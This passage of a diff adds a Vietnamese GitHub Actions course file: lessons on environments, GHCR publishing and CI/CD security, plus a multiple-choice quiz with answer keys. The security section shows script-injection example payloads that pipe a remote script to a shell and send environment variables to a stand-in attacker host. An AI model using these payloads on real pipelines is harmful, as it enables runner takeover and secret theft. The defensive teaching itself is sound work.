+        "snippet": "# === File 1: org/platform-workflows/.github/workflows/docker-release.yml ===\non:\n  workflow_call:\n    inputs:\n      image_name:\n        required: true\n        type: string\n    secrets:\n      SIGNING_KEY:\n        required: false\n    outputs:\n      image_digest:\n        description: \"Published OCI image digest\"\n        value: ${{ jobs.publish.outputs.digest }}\n\njobs:\n  publish:\n    runs-on: ubuntu-24.04\n    outputs:\n      digest: ${{ steps.build.outputs.digest }}\n    steps:\n      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n      - id: build\n        run: echo \"digest=sha256:abc123...\" >> \"$GITHUB_OUTPUT\"\n\n# === File 2: Caller Workflow trong app repo ===\njobs:\n  release-image:\n    uses: my-org/platform-workflows/.github/workflows/docker-release.yml@f8e2c1a9d0b4e7f6a1234567890abcdef1234567\n    with:\n      image_name: checkout-service\n    secrets: inherit"
+      },
+      "callout": {
+        "type": "warning",
+        "title": "Bài học từ sự cố chuỗi cung ứng tj-actions/changed-files",
+        "text": "Kẻ tấn công từng chiếm quyền một action phổ biến và di chuyển hàng loạt các tag phiên bản (`@v35`, `@v45`...) sang commit chứa mã độc trích xuất secrets từ bộ nhớ runner. Việc ghim full commit SHA kết hợp Dependabot tự động mở PR cập nhật SHA giúp bạn miễn nhiễm với kiểu tấn công này."
+      }
+    },
+    {
+      "id": "deployment-and-environments",
+      "title": "7. Deployment Pipelines, Environments & GHCR",
+      "summary": "Kiểm soát phát hành Production an toàn với GitHub Environments, Protection Rules (Required Reviewers, Wait Timer, Branch Policies), phân cấp Secrets/Vars và xuất bản container lên GHCR.",
+      "content": [
+        "**GitHub Environments** mô hình hóa các môi trường triển khai thực tế (`development`, `staging`, `production`) ngay trong quy trình CI/CD. Mỗi environment có thể gắn **Deployment Protection Rules** gồm: **Required Reviewers** (tối đa 6 cá nhân hoặc team phải phê duyệt thủ công trước khi job chạy), **Wait Timer** (tạm dừng một khoảng thời gian cố định từ 1 đến 43.200 phút để quan sát hoặc hủy deploy), **Deployment Branches and Tags** (chỉ cho phép nhánh `main` hoặc tag `v*` được deploy lên `production`), và Custom Protection Rules tích hợp với hệ thống monitoring bên ngoài (Datadog, Sentry).",
+        "Điểm cực kỳ an toàn của GitHub Environments là **Environment Secrets chỉ được inject vào runner SAU KHI tất cả protection rules đã được thông qua**. Khi có biến hoặc secret trùng tên ở nhiều cấp, thứ tự ưu tiên ghi đè là **Environment > Repository > Organization**. Bạn cũng nên khai báo `environment.url` để gắn liên kết trực tiếp tới ứng dụng (hoặc Preview Environment của PR) ngay trên giao diện GitHub Deployments.",
+        "Để lưu trữ container images tích hợp mượt mà không cần quản lý tài khoản Docker Hub ngoài, **GitHub Container Registry (`ghcr.io`)** cho phép xác thực trực tiếp bằng `GITHUB_TOKEN` miễn là job khai báo quyền `packages: write`. Kết hợp `docker/metadata-action` để tự động sinh image tags theo SemVer/branch/SHA và OCI labels (`org.opencontainers.image.source`), rồi đẩy lên `ghcr.io` bằng `docker/build-push-action`."
+      ],
+      "keyPoints": [
+        "Thứ tự ưu tiên ghi đè (Precedence) của Secrets và Variables: **Environment > Repository > Organization**.",
+        "Job gắn `environment: production` sẽ dừng ở trạng thái **Waiting** và **không được cấp phát runner hay đọc Environment Secrets** cho tới khi Required Reviewers phê duyệt.",
+        "Luôn cấu hình **Deployment Branches/Tags policy** cho `production` (ví dụ chỉ nhánh `main` hoặc tag `v*.*.*`) để ngăn developer mở nhánh tính năng tự gọi deploy lên production.",
+        "Đẩy Docker image lên **GHCR (`ghcr.io`)** chỉ cần `permissions: packages: write`, đăng nhập qua `docker/login-action` với `username: ${{ github.actor }}` và `password: ${{ secrets.GITHUB_TOKEN }}`.",
+        "Luôn đặt `concurrency` với **`cancel-in-progress: false`** cho job deployment để các lượt triển khai xếp hàng an toàn."
+      ],
+      "code": {
+        "lang": "yaml",
+        "title": "Build & Push GHCR + Deploy Production với Environment Protection",
+        "snippet": "name: Build & Deploy Production\n\non:\n  push:\n    tags: ['v*.*.*']\n\npermissions:\n  contents: read\n\njobs:\n  publish-ghcr:\n    runs-on: ubuntu-24.04\n    permissions:\n      contents: read\n      packages: write\n    outputs:\n      image_ref: ${{ steps.meta.outputs.tags }}\n      digest: ${{ steps.push.outputs.digest }}\n    steps:\n      - uses: actions/checkout@v4\n      - uses: docker/login-action@v3\n        with:\n          registry: ghcr.io\n          username: ${{ github.actor }}\n          password: ${{ secrets.GITHUB_TOKEN }}\n      - id: meta\n        uses: docker/metadata-action@v5\n        with:\n          images: ghcr.io/${{ github.repository }}\n          tags: |\n            type=semver,pattern={{version}}\n            type=sha,prefix=sha-\n      - id: push\n        uses: docker/build-push-action@v6\n        with:\n          context: .\n          push: true\n          tags: ${{ steps.meta.outputs.tags }}\n          labels: ${{ steps.meta.outputs.labels }}\n\n  deploy-prod:\n    needs: publish-ghcr\n    runs-on: ubuntu-24.04\n    environment:\n      name: production\n      url: https://api.example.com\n    concurrency:\n      group: deploy-production\n      cancel-in-progress: false\n    steps:\n      - name: Rollout new image digest\n        run: |\n          echo \"Deploying ${{ needs.publish-ghcr.outputs.digest }} to ${{ vars.K8S_CLUSTER }}\" "
+      },
+      "callout": {
+        "type": "tip",
+        "title": "Gắn fetch-depth: 0 cho job Release / Semantic Versioning",
+        "text": "Mặc định `actions/checkout@v4` chỉ tải duy nhất 1 commit gần nhất (`fetch-depth: 1`). Khi dùng các công cụ tính SemVer tự động hoặc sinh Changelog từ lịch sử Git tags, hãy đặt `with: fetch-depth: 0` để lấy đầy đủ commit history và tags."
+      }
+    },
+    {
+      "id": "security-and-best-practices",
+      "title": "8. Bảo mật CI/CD: GITHUB_TOKEN, OIDC, Script Injection & CodeQL",
+      "summary": "Áp dụng nguyên tắc đặc quyền tối thiểu cho GITHUB_TOKEN, loại bỏ hoàn toàn Static Cloud Keys bằng OIDC Keyless Auth, chống Script Injection và tích hợp DevSecOps với Dependabot & CodeQL.",
+      "content": [
+        "CI/CD pipeline là mục tiêu giá trị cao vì nó nắm giữ quyền deploy lên hạ tầng production. Lớp phòng thủ đầu tiên là **Least Privilege cho `GITHUB_TOKEN`**: đặt `permissions: {}` hoặc `permissions: contents: read` ngay ở đầu file workflow, sau đó chỉ mở rộng đúng quyền tối thiểu ở cấp job (ví dụ `packages: write`, `pull-requests: write`, `security-events: write`). Lưu ý rằng các hành động tạo commit hay mở PR bằng `GITHUB_TOKEN` mặc định sẽ **không kích hoạt workflow mới** để tránh vòng lặp đệ quy vô hạn.",
+        "Lớp phòng thủ thứ hai là loại bỏ hoàn toàn AWS Access Key, GCP JSON Key hay Azure Client Secret tĩnh bằng **OIDC (OpenID Connect) Keyless Authentication**. Khi job khai báo `permissions: id-token: write`, GitHub sẽ phát hành một short-lived JWT đã ký chứa các claim định danh chính xác (`repository`, `ref`, `environment`, `job_workflow_ref`). Cloud Provider (AWS IAM Trust Policy, GCP Workload Identity Federation, Azure Federated Credentials) xác minh JWT đó và cấp temporary credentials chỉ tồn tại trong vài phút. Khi viết Trust Policy, **tuyệt đối phải siết chặt điều kiện `sub` claim** tới đúng tổ chức, repository và nhánh/environment (ví dụ `repo:my-org/my-app:environment:production`) — dùng wildcard quá rộng sẽ mở cửa cho kho mã nguồn khác assume role của bạn.",
+        "Lỗ hổng lập trình phổ biến nhất trong GitHub Actions là **Script Injection**: khi bạn nội suy trực tiếp biến người dùng có thể kiểm soát (như `${{ github.event.issue.title }}`, `${{ github.event.pull_request.body }}`, `${{ github.head_ref }}`) vào trong khối `run:`. Vì GitHub thay thế `${{ ... }}` **trước khi** gửi script cho shell thực thi, kẻ tấn công chỉ cần đặt tiêu đề PR chứa `\"; curl attacker.com/pwn | sh #` để chiếm quyền runner. Cách khắc phục chuẩn mực là luôn truyền dữ liệu đó qua khối **`env:`** rồi tham chiếu bằng biến shell đã bọc ngoặc kép (`\"$PR_TITLE\"`). Cuối cùng, bật **Dependabot** cho hệ sinh thái `github-actions`, tích hợp **CodeQL** (cần `security-events: write` để upload SARIF), và dùng `actions/attest-build-provenance` để ký chứng thực nguồn gốc SLSA cho artifacts."
+      ],
+      "keyPoints": [
+        "Đặt **`permissions: contents: read`** (hoặc `permissions: {}`) ở cấp workflow và chỉ cấp quyền ghi tối thiểu ở đúng job cần thiết.",
+        "Dùng **OIDC (`id-token: write`)** để xác thực không mật khẩu vào AWS/GCP/Azure — zero long-lived static secrets và tự động giới hạn quyền theo `sub` claim.",
+        "**Chống Script Injection**: tuyệt đối không viết `${{ github.event.* }}` trực tiếp trong `run:`; luôn gán qua `env:` và đọc bằng biến shell `\"$VAR\"`.",
+        "Dùng lệnh `echo \"::add-mask::$DYNAMIC_SECRET\"` ngay khi nhận được token động (ví dụ từ HashiCorp Vault) để che dấu giá trị đó khỏi toàn bộ log phía sau.",
+        "Cấu hình `.github/dependabot.yml` với `package-ecosystem: github-actions` để tự động cập nhật phiên bản & commit SHA cho các actions, kết hợp **CodeQL** quét SAST tự động."
+      ],
+      "code": {
+        "lang": "yaml",
+        "title": "AWS OIDC Keyless Deploy + Chống Script Injection + Dependabot",
+        "snippet": "# === .github/workflows/secure-deploy.yml ===\nname: Secure AWS OIDC Deploy\n\non:\n  pull_request:\n    branches: [main]\n\npermissions:\n  contents: read\n\njobs:\n  safe-pr-check:\n    runs-on: ubuntu-24.04\n    steps:\n      - name: Safe handling of untrusted PR title (NO Script Injection)\n        env:\n          PR_TITLE: ${{ github.event.pull_request.title }}\n        run: |\n          # AN TOÀN: PR_TITLE nằm trong env, không bị shell parse làm câu lệnh\n          echo \"Checking PR title format: $PR_TITLE\"\n\n  deploy-aws-oidc:\n    if: github.event_name == 'push' && github.ref == 'refs/heads/main'\n    runs-on: ubuntu-24.04\n    environment: production\n    permissions:\n      id-token: write   # Bắt buộc để lấy OIDC JWT từ GitHub\n      contents: read\n    steps:\n      - uses: actions/checkout@v4\n      - name: Configure AWS credentials via OIDC (Zero Static Keys)\n        uses: aws-actions/configure-aws-credentials@v4\n        with:\n          role-to-assume: arn:aws:iam::123456789012:role/github-prod-deploy\n          aws-region: ap-southeast-1\n      - run: aws sts get-caller-identity\n\n# === .github/dependabot.yml ===\n# version: 2\n# updates:\n#   - package-ecosystem: \"github-actions\"\n#     directory: \"/\"\n#     schedule:\n#       interval: \"weekly\" "
+      },
+      "callout": {
+        "type": "warning",
+        "title": "Ví dụ thực tế về lỗ hổng Script Injection",
+        "text": "Nếu workflow viết `run: echo \"Title: ${{ github.event.issue.title }}\"`, kẻ tấn công chỉ cần tạo Issue với tiêu đề `foo\"; env | curl -X POST -d @- https://evil.test #`. GitHub sẽ render ra lệnh shell thực thi thẳng `env | curl ...` và đánh cắp toàn bộ biến môi trường. Đưa vào `env:` sẽ vô hiệu hóa hoàn toàn kỹ thuật này."
+      }
+    }
+  ],
+  "questions": [
+    {
+      "id": 1,
+      "difficulty": "basic",
+      "question": "Các file cấu hình workflow YAML của GitHub Actions bắt buộc phải được đặt trong thư mục nào của repository?",
+      "options": [
+        ".github/actions/",
+        ".github/workflows/",
+        ".workflows/",
+        "ci/github/"
+      ],
+      "answer": 1,
+      "explanation": "GitHub Actions chỉ tự động phát hiện và thực thi các file workflow có đuôi `.yml` hoặc `.yaml` nằm trực tiếp trong thư mục `.github/workflows/` ở gốc repository.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 2,
+      "difficulty": "basic",
+      "question": "Mặc định, khi một workflow định nghĩa 3 jobs (`lint`, `test`, `security-scan`) mà không khai báo `needs:`, chúng sẽ thực thi theo thứ tự nào?",
+      "options": [
+        "Chạy tuần tự từ trên xuống dưới theo thứ tự khai báo trong file YAML",
+        "Chạy tuần tự theo thứ tự bảng chữ cái của tên job",
+        "Chạy song song đồng thời trên các runner độc lập",
+        "Chỉ chạy job đầu tiên và bỏ qua các job còn lại"
+      ],
+      "answer": 2,
+      "explanation": "Theo thiết kế mặc định của GitHub Actions, tất cả các jobs trong cùng một workflow chạy song song (parallel) trên các runner instance riêng biệt để tối ưu tốc độ.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 3,
+      "difficulty": "basic",
+      "question": "Từ khóa YAML nào được dùng để khai báo job `deploy` chỉ được chạy sau khi cả `build` và `test` hoàn thành thành công?",
+      "options": [
+        "depends_on: [build, test]",
+        "after: [build, test]",
+        "requires: [build, test]",
+        "needs: [build, test]"
+      ],
+      "answer": 3,
+      "explanation": "Thuộc tính `needs:` xác định danh sách các job tiên quyết phải hoàn thành thành công trước khi job hiện tại bắt đầu, tạo thành đồ thị phụ thuộc DAG.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 4,
+      "difficulty": "basic",
+      "question": "Trong một step của GitHub Actions, sự khác biệt chính giữa `uses:` và `run:` là gì?",
+      "options": [
+        "`uses:` gọi một Action đóng gói sẵn (hoặc Reusable Workflow ở cấp job); `run:` thực thi trực tiếp lệnh command-line trên shell của runner",
+        "`uses:` chỉ chạy được trên Docker container; `run:` chỉ chạy được trên Linux",
+        "`uses:` chạy song song các lệnh; `run:` chạy tuần tự các lệnh",
+        "`uses:` chỉ dùng cho các action do GitHub viết; `run:` dùng cho script bên thứ ba"
+      ],
+      "answer": 0,
+      "explanation": "`uses:` tải và thực thi một Action tái sử dụng (như `actions/checkout@v4`), còn `run:` chạy trực tiếp các câu lệnh shell (bash, pwsh, sh...) trên hệ điều hành của runner.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 5,
+      "difficulty": "basic",
+      "question": "Event trigger nào cho phép kỹ sư DevOps kích hoạt chạy workflow thủ công từ giao diện GitHub UI, GitHub CLI hoặc REST API kèm các tham số đầu vào (`inputs`)?",
+      "options": [
+        "manual_trigger",
+        "workflow_dispatch",
+        "repository_run",
+        "workflow_call"
+      ],
+      "answer": 1,
+      "explanation": "`on: workflow_dispatch` bật nút 'Run workflow' trên tab Actions của GitHub UI và cho phép nhận các tham số `inputs` (string, boolean, choice, environment).",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 6,
+      "difficulty": "basic",
+      "question": "Khi cấu hình trigger `schedule` với cú pháp cron (ví dụ `cron: '0 3 * * *'`), GitHub Actions luôn tính thời gian theo múi giờ nào?",
+      "options": [
+        "Múi giờ trình duyệt của người tạo file workflow",
+        "Múi giờ của máy chủ runner được cấp phát",
+        "UTC (Coordinated Universal Time)",
+        "Múi giờ cấu hình trong Organization Settings"
+      ],
+      "answer": 2,
+      "explanation": "Mọi lịch cron trong `on: schedule` của GitHub Actions đều chạy theo chuẩn UTC. Ví dụ 03:00 UTC tương ứng 10:00 sáng theo giờ Việt Nam (UTC+7).",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 7,
+      "difficulty": "intermediate",
+      "question": "Điều gì xảy ra với các workflow dùng trigger `schedule` trên một public repository nếu không có hoạt động commit/repository nào trong 60 ngày liên tiếp?",
+      "options": [
+        "Workflow tự động giảm tần suất xuống còn 1 lần/tuần",
+        "Workflow chuyển sang chạy trên self-hosted runner miễn phí",
+        "Workflow báo lỗi exit code 1 ở mỗi lần chạy tiếp theo",
+        "GitHub tự động vô hiệu hóa (disable) các scheduled workflows của repository đó"
+      ],
+      "answer": 3,
+      "explanation": "Để tránh lãng phí tài nguyên trên các repo không còn duy trì, GitHub tự động disable các scheduled workflows trên public repository sau 60 ngày không có hoạt động.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 8,
+      "difficulty": "basic",
+      "question": "Phát biểu nào sau đây ĐÚNG về cách các `steps` trong cùng một `job` thực thi?",
+      "options": [
+        "Các steps chạy tuần tự trên cùng một runner instance và chia sẻ chung filesystem (`$GITHUB_WORKSPACE`)",
+        "Mỗi step được cấp một máy ảo mới hoàn toàn sạch và không thấy file của step trước",
+        "Các steps trong cùng một job chạy song song nếu không khai báo `needs:`",
+        "Các steps không thể đọc chung biến môi trường khai báo ở cấp `job.env`"
+      ],
+      "answer": 0,
+      "explanation": "Tất cả steps trong cùng một job chạy tuần tự trên cùng một runner vật lý/ảo, chia sẻ chung thư mục làm việc (`$GITHUB_WORKSPACE`) nên file sinh ra ở step 1 có thể dùng ngay ở step 2.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 9,
+      "difficulty": "intermediate",
+      "question": "Khai báo `defaults.run.working-directory: ./backend` ở cấp độ job có tác dụng gì?",
+      "options": [
+        "Thay đổi thư mục checkout mặc định của `actions/checkout` sang `./backend`",
+        "Đặt thư mục làm việc mặc định là `./backend` cho tất cả các step `run:` trong job đó (trừ khi step ghi đè riêng)",
+        "Chỉ áp dụng cho các step dùng `uses:` (Custom Actions)",
+        "Tự động tạo thư mục `./backend` nếu chưa tồn tại trên runner"
+      ],
+      "answer": 1,
+      "explanation": "`defaults.run` chỉ áp dụng cho các step `run:` trong phạm vi workflow hoặc job đó, giúp không phải lặp lại `working-directory` hay `shell` ở từng step. Nó không áp dụng cho `uses:`.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 10,
+      "difficulty": "intermediate",
+      "question": "Nếu không khai báo `timeout-minutes` trên một job, thời gian thực thi tối đa mặc định trước khi GitHub tự động hủy job đó là bao lâu?",
+      "options": [
+        "30 phút",
+        "60 phút",
+        "360 phút (6 giờ)",
+        "Không giới hạn thời gian"
+      ],
+      "answer": 2,
+      "explanation": "Giá trị mặc định của `timeout-minutes` trên một job là 360 phút (6 giờ). Best practice luôn đặt `timeout-minutes` ngắn hơn (10–30 phút) để tránh job treo ngốn quota phút chạy.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 11,
+      "difficulty": "intermediate",
+      "question": "Khi bạn thêm một file workflow mới chỉ dùng trigger `on: schedule` trên nhánh `feature/nightly-job` (chưa merge), tại sao workflow đó không tự động chạy theo lịch cron?",
+      "options": [
+        "Vì cron chỉ hỗ trợ chạy trên tag chứ không hỗ trợ branch",
+        "Vì phải chạy thủ công `workflow_dispatch` lần đầu tiên mới kích hoạt cron",
+        "Vì GitHub chỉ đọc và chạy `schedule` workflow từ nhánh mặc định (default branch, thường là `main`)",
+        "Vì cron tối thiểu chỉ được chạy 1 lần mỗi ngày"
+      ],
+      "answer": 2,
+      "explanation": "Trigger `schedule` chỉ hoạt động với file workflow nằm trên commit mới nhất của nhánh mặc định (default branch). Nhánh feature chưa merge sẽ không kích hoạt cron.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 12,
+      "difficulty": "intermediate",
+      "question": "Sự khác biệt cốt lõi giữa hai event `workflow_run` và `workflow_call` là gì?",
+      "options": [
+        "`workflow_run` kích hoạt một workflow độc lập SAU KHI một workflow khác hoàn thành (hoặc được yêu cầu); `workflow_call` cho phép một workflow gọi trực tiếp workflow khác như một job tái sử dụng bên trong cùng một run",
+        "`workflow_run` chạy đồng bộ bên trong caller job; `workflow_call` chạy bất đồng bộ ở run khác",
+        "`workflow_run` chỉ hỗ trợ public repo; `workflow_call` chỉ hỗ trợ enterprise repo",
+        "Hai trigger hoàn toàn giống nhau và có thể thay thế cho nhau"
+      ],
+      "answer": 0,
+      "explanation": "`workflow_run` tạo một workflow run mới hoàn toàn tách biệt sau sự kiện của workflow trước (thường dùng xử lý an toàn artifact từ fork PR); còn `workflow_call` nhúng Reusable Workflow trực tiếp làm job trong cùng run.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 13,
+      "difficulty": "advanced",
+      "question": "Developer muốn push một commit chỉ cập nhật file `README.md` và bỏ qua toàn bộ workflow kích hoạt bởi `push` và `pull_request` mà không sửa file YAML. Chuỗi nào thêm vào commit message sẽ đạt được điều này?",
+      "options": [
+        "`--no-actions` ở đầu commit message",
+        "`[skip ci]` hoặc `[ci skip]` hoặc `skip-checks: true` (ở dòng trailer)",
+        "`#ignore-workflow` ở bất kỳ đâu trong commit",
+        "`@github-actions disable` trong phần mô tả commit"
+      ],
+      "answer": 1,
+      "explanation": "GitHub Actions tự động bỏ qua workflow kích hoạt bởi `push` và `pull_request` nếu commit message chứa `[skip ci]`, `[ci skip]`, `[no ci]`, `[skip actions]`, `[actions skip]` hoặc trailer `skip-checks: true`.",
+      "category": "Core & YAML"
+    },
+    {
+      "id": 14,
+      "difficulty": "intermediate",
+      "question": "Khi khai báo `on: pull_request` mà KHÔNG chỉ định rõ mục `types:`, mặc định workflow sẽ kích hoạt trên những hành động (activity types) nào của Pull Request?",
+      "options": [
+        "Tất cả mọi hành động kể cả `labeled`, `closed`, `assigned`",
+        "Chỉ `opened` và `closed`",
+        "`opened`, `synchronize` và `reopened`",
+        "Chỉ khi PR được bấm `ready_for_review` và `merged`"
+      ],
+      "answer": 2,
+      "explanation": "Mặc định `on: pull_request` chỉ lắng nghe 3 activity types: `opened` (tạo mới), `synchronize` (push thêm commit lên PR branch) và `reopened` (mở lại PR đã đóng).",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 15,
+      "difficulty": "intermediate",
+      "question": "Điều gì xảy ra nếu bạn cấu hình ĐỒNG THỜI cả `branches:` và `branches-ignore:` bên trong cùng một trigger `on.push`?",
+      "options": [
+        "`branches-ignore` sẽ ghi đè các nhánh trong `branches`",
+        "GitHub sẽ ưu tiên `branches` và bỏ qua `branches-ignore`",
+        "Workflow chỉ chạy trên default branch",
+        "Workflow không hợp lệ (invalid syntax) vì `branches` và `branches-ignore` loại trừ lẫn nhau"
+      ],
+      "answer": 3,
+      "explanation": "Các cặp bộ lọc `branches`/`branches-ignore`, `tags`/`tags-ignore`, và `paths`/`paths-ignore` là mutually exclusive. Để loại trừ trong `branches:`, hãy dùng dấu chấm than `!` (ví dụ `branches: ['releases/**', '!releases/**-alpha']`).",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 16,
+      "difficulty": "intermediate",
+      "question": "Trong một monorepo, bạn muốn workflow của microservice `payments` chỉ chạy trên `pull_request` khi có thay đổi file trong thư mục `services/payments/` hoặc `libs/common/`. Cấu hình bộ lọc nào chính xác?",
+      "options": [
+        "`paths: ['services/payments/**', 'libs/common/**']`",
+        "`files: ['services/payments/*', 'libs/common/*']`",
+        "`paths-ignore: ['services/payments/**', 'libs/common/**']`",
+        "`working-directory: ['services/payments', 'libs/common']`"
+      ],
+      "answer": 0,
+      "explanation": "Bộ lọc `paths:` với glob pattern `**` khớp đệ quy mọi file và thư mục con bên trong `services/payments/` và `libs/common/`.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 17,
+      "difficulty": "intermediate",
+      "question": "Một workflow có `paths: ['backend/**']` được đặt làm **Required Status Check** trong Branch Protection của nhánh `main`. Chuyện gì xảy ra khi có PR chỉ sửa file `frontend/app.tsx`?",
+      "options": [
+        "GitHub tự động đánh dấu status check đó là Passed (xanh)",
+        "PR bị kẹt mãi ở trạng thái `Expected — Waiting for status to be reported` và không thể merge",
+        "Workflow tự động bỏ qua `paths:` filter và vẫn chạy bình thường",
+        "Branch Protection tự động tắt đối với PR đó"
+      ],
+      "answer": 1,
+      "explanation": "Khi workflow bị skip do `paths:` filter, nó không tạo bất kỳ check run nào. Vì nhánh `main` yêu cầu check đó phải báo cáo thành công, PR sẽ bị kẹt vĩnh viễn. Cần bỏ `paths:` ở trigger và lọc bên trong job (như dùng `dorny/paths-filter`).",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 18,
+      "difficulty": "basic",
+      "question": "Mục đích chính khi cấu hình `concurrency` với `cancel-in-progress: true` trong workflow CI của Pull Request là gì?",
+      "options": [
+        "Chạy song song nhiều bản build cho cùng một PR để tăng tốc",
+        "Chặn không cho các PR khác nhau chạy cùng lúc trong toàn repository",
+        "Tự động hủy workflow run cũ của cùng một PR ngay khi developer push commit mới, giúp tiết kiệm tài nguyên runner",
+        "Tự động đóng PR nếu workflow bị thất bại"
+      ],
+      "answer": 2,
+      "explanation": "Khi developer push liên tiếp 3 commit lên PR trong 2 phút, `cancel-in-progress: true` sẽ hủy ngay các run cũ lỗi thời trong cùng concurrency group, tiết kiệm thời gian chờ và phút chạy runner.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 19,
+      "difficulty": "intermediate",
+      "question": "Tại sao đối với job triển khai hạ tầng Production (như `terraform apply` hoặc `helm upgrade`), bạn KHÔNG NÊN bật `cancel-in-progress: true`?",
+      "options": [
+        "Vì GitHub không cho phép dùng `concurrency` trên nhánh `main`",
+        "Vì hủy job đang deploy giữa chừng có thể làm kẹt state lock (Terraform lock) hoặc để lại hệ thống ở trạng thái nửa vời không nhất quán",
+        "Vì `cancel-in-progress: true` sẽ xóa toàn bộ Environment Secrets",
+        "Vì nó làm tăng gấp đôi số lượng runner cần thiết"
+      ],
+      "answer": 1,
+      "explanation": "Nếu một job `terraform apply` hoặc DB migration bị kill ngang khi đang ghi thay đổi, hạ tầng có thể rơi vào trạng thái hỏng hoặc bị treo lock. Luôn đặt `cancel-in-progress: false` cho deployment jobs.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 20,
+      "difficulty": "advanced",
+      "question": "Sự khác biệt bảo mật quan trọng nhất giữa trigger `pull_request` và `pull_request_target` khi một contributor bên ngoài mở PR từ fork repository là gì?",
+      "options": [
+        "`pull_request` có quyền ghi vào repo gốc, còn `pull_request_target` chỉ có quyền đọc",
+        "`pull_request` không hỗ trợ chạy trên Ubuntu runner, còn `pull_request_target` có",
+        "`pull_request_target` chạy trong ngữ cảnh base branch nên có quyền truy cập repository secrets và `GITHUB_TOKEN` có quyền ghi; trong khi `pull_request` từ fork chỉ có token read-only và không có secrets",
+        "`pull_request_target` tự động cô lập mạng internet của runner"
+      ],
+      "answer": 2,
+      "explanation": "Với fork PR, `pull_request` chạy trong sandbox an toàn (không có secrets, token read-only). Ngược lại, `pull_request_target` chạy ở ngữ cảnh base repo nên có đầy đủ secrets và token read/write.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 21,
+      "difficulty": "advanced",
+      "question": "Kịch bản tấn công 'Pwn Request' cho phép kẻ tấn công đánh cắp secrets của repository xảy ra khi workflow kết hợp `on: pull_request_target` với hành động nguy hiểm nào?",
+      "options": [
+        "Gắn nhãn (label) tự động lên Pull Request bằng GitHub API",
+        "Đăng bình luận chào mừng contributor mới bằng `actions/github-script`",
+        "Chạy `actions/checkout` mặc định (không truyền `ref:`) để đọc file `CODEOWNERS` của base branch",
+        "Chạy `actions/checkout` với `ref: ${{ github.event.pull_request.head.sha }}` rồi chạy lệnh build/test (`npm ci`, `make`, `pytest`) trên mã nguồn từ fork PR"
+      ],
+      "answer": 3,
+      "explanation": "Checkout mã nguồn chưa được kiểm duyệt từ `head.sha` của fork PR trong khi đang chạy với quyền lực và secrets của `pull_request_target` cho phép mã độc (ví dụ `postinstall` script) thực thi tùy ý và trích xuất toàn bộ secrets.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 22,
+      "difficulty": "intermediate",
+      "question": "Khi bạn cấu hình cả `branches: [main]` và `paths: ['docs/**']` bên trong cùng một trigger `on.push`, mối quan hệ logic giữa hai bộ lọc này là gì?",
+      "options": [
+        "AND — Workflow chỉ chạy khi push vào nhánh `main` VÀ có ít nhất một file thay đổi trong `docs/**`",
+        "OR — Workflow chạy khi push vào `main` HOẶC khi bất kỳ nhánh nào sửa `docs/**`",
+        "Chỉ `paths` có hiệu lực, `branches` bị bỏ qua",
+        "Chỉ `branches` có hiệu lực, `paths` bị bỏ qua"
+      ],
+      "answer": 0,
+      "explanation": "Khi kết hợp cả branch filter và path filter trong cùng một event (`push` hoặc `pull_request`), cả hai điều kiện phải đồng thời thỏa mãn (toán tử logic AND).",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 23,
+      "difficulty": "intermediate",
+      "question": "Để workflow phát hành phiên bản tự động chạy mỗi khi có Git tag theo chuẩn Semantic Versioning bắt đầu bằng chữ `v` (như `v1.4.2`) được push lên repo, cấu hình nào đúng?",
+      "options": [
+        "`on: { push: { branches: ['v*'] } }`",
+        "`on: { push: { tags: ['v*'] } }`",
+        "`on: { tag_create: { pattern: 'v*' } }`",
+        "`on: { release: { tags: ['v*'] } }`"
+      ],
+      "answer": 1,
+      "explanation": "Sự kiện `push` hỗ trợ bộ lọc `tags:` với glob pattern (ví dụ `tags: ['v*']` hoặc `tags: ['v[0-9]+.[0-9]+.[0-9]+']`) để kích hoạt workflow khi tag mới được push.",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 24,
+      "difficulty": "basic",
+      "question": "Workflow cấu hình `on: { release: { types: [published] } }` sẽ được kích hoạt tại thời điểm nào?",
+      "options": [
+        "Ngay khi tạo một bản nháp (Draft) Release chưa công bố",
+        "Mỗi khi có một commit mới được push lên nhánh `main`",
+        "Khi một GitHub Release chính thức được xuất bản (published)",
+        "Khi người dùng xóa một Git tag cũ"
+      ],
+      "answer": 2,
+      "explanation": "Activity type `published` của sự kiện `release` chỉ kích hoạt khi Release được phát hành chính thức (không chạy khi lưu Draft hoặc khi tạo Pre-release nếu bạn kiểm tra thêm `!github.event.release.prerelease`).",
+      "category": "Triggers & Concurrency"
+    },
+    {
+      "id": 25,
+      "difficulty": "intermediate",
+      "question": "Trong khối `concurrency`, việc đặt `group: ${{ github.workflow }}-${{ github.ref }}` mang lại hành vi điều phối nào?",
+      "options": [
+        "Chỉ cho phép 1 workflow duy nhất chạy trong toàn bộ repository tại một thời điểm",
+        "Nhóm các lượt chạy theo từng workflow và từng nhánh/PR riêng biệt, tránh việc push lên nhánh A hủy nhầm build của nhánh B hoặc workflow khác",
+        "Tự động chạy song song tất cả các job có cùng tên nhánh",
+        "Gộp các commit trên nhiều nhánh thành một lần chạy duy nhất"
+      ],
+      "answer": 1,
+      "explanation": "Kết hợp `github.workflow` và `github.ref` tạo ra khóa concurrency riêng cho từng (workflow, branch/PR), đảm bảo tính độc lập giữa các nhánh và các workflow khác nhau.",
+      "category": "Triggers & Concurrency"
+    },
+    {
